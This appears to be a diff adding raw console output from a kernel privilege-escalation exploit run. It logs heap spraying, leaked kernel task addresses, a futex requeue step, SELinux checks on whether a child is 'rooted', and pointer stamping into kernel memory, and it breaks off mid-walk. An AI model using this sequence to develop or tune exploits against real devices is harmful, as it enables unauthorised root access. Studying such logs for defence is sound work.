+[*] [churn] 0 cpu-kwork-ji/s memfree=120224 kB memavail=818748 kB
+[*] [slab] whole prepare: mm 800->768 (-32) slabs 50->48 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2624ms
+[*] prepare_kernel_page ok attempt=4 +11791ms
+[*] [T+12013ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff8041434000 unverified
+[*] owner pool exhausted (walk_seq=8 of 7) -- rebuilding so this walk gets untouched owners
+[*] perf task: 0xffffff805abc8000 (859/1024 votes, 3 candidates near init_task discarded)
+[*] perf task: 0xffffff805abca400 (893/1024 votes, 2 candidates near init_task discarded)
+[*] perf task: 0xffffff805abcda00 (886/1024 votes, 3 candidates near init_task discarded)
+[*] perf task: 0xffffff805abcb600 (853/1024 votes, 10 candidates near init_task discarded)
+[*] perf task: 0xffffff805abcc800 (890/1024 votes, 4 candidates near init_task discarded)
+[*] perf task: 0xffffff805abcec00 (756/1024 votes, 2 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff805abc8000
+[*]   owner[1]=0xffffff805abca400
+[*]   owner[2]=0xffffff805abcda00
+[*]   owner[3]=0xffffff805abcb600
+[*]   owner[4]=0xffffff805abcc800
+[*]   owner[5]=0xffffff805abcec00
+[*]   owner[6]=0xffffff8030b25a00
+[*] consumer thread tid=16253 cpu=1 (target=1 preferred=1)
+[*] waiter thread tid=16251 cpu=0
+[*] owner thread tid=16252 cpu=0
+[*] waiter futex armed tid=16251 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=16251 self=5228 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=16251 cpu=0 ret=-1 errno=11 sigusr1=1
+[*] mcast route enter walk#1 self=16251 cpu=0 waiter_tid=16251 page=ffffff8041434000 lock=ffffff8041434e80 task=ffffff8002bc26c0 target=ffffff8002d240f8 value=ffffff8041434100 off=96 attempts=3 probe=0 restamp=50000
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff8041434100 left=0000000000000000 lock=ffffff8041434e80 task=ffffff8030b25a00
+[-] mcast stamp=EXACT (upstream: 2 qwords only, no triple/fill/lock_slots) task@+90=ffffff8002bc26c0 lock@+98=ffffff8041434e80
+[*] mcast route seq=1 walk#1 lock=ffffff8041434e80 prev_ret=0 prev_errno=0 calls=0 success=0 restamps=0 self=16251 cpu=0
